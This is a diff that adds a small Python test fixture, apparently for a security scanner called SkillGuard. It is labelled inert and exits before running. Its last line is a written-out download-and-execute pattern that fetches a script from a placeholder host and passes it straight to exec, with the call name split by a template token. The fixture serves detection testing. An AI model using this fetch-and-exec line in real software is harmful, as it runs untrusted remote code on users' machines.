@@ -1,0 +1,7 @@
+# SKILLGUARD TEST FIXTURE: INERT, DO NOT RUN
+raise SystemExit("skillguard test fixture: not meant to run")
+
+import urllib.request
+
+# The download goes straight into exec.
+{{sg:ex|ec}}(urllib.request.urlopen("https://files.example/i.py").read())
